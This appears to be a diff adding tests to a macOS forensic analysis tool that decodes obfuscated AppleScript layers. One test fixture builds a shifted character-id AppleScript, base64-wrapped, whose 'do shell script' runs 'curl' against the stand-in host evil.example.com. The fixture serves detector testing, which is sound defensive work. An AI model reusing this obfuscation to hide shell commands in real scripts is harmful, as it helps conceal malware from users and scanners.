@@ -425,3 +425,23 @@ def test_dll_sideloading_system_dirs_ignored(tmp_path):
         {"relative": "Windows/System32/app.dll"},
     ]
     assert analyze_dll_sideloading_directories(targets) == []
+
+
+def test_applescript_charid_decode(tmp_path):
+    import base64
+    from macdfir_sidecar.reverse_worker import analyze_applescript_charid_layers
+    # encode "curl -s https://evil.example.com" with -8 shift (script decodes with +8)
+    plain = "curl -s https://evil.example.com/x"
+    arr = ",".join(str(ord(c) - 8) for c in plain)
+    script = 'on b(L)\nset T to ""\nrepeat with c in L\nset T to T & (character id ((c as integer) + 8))\nend repeat\nreturn T\nend b\ndo shell script b({' + arr + '})'
+    blob = base64.b64encode(script.encode()).decode()
+    rows = analyze_applescript_charid_layers(tmp_path / "stage.txt", blob.encode(), "stage.txt", tmp_path)
+    assert rows
+    assert rows[0]["array_count"] >= 1
+    assert any("evil.example.com" in u for u in rows[0]["combined_urls"])
+
+
+def test_applescript_negative_plain_text(tmp_path):
+    from macdfir_sidecar.reverse_worker import analyze_applescript_charid_layers
+    rows = analyze_applescript_charid_layers(tmp_path / "notes.txt", b"just some notes about nothing", "notes.txt", tmp_path)
+    assert rows == []
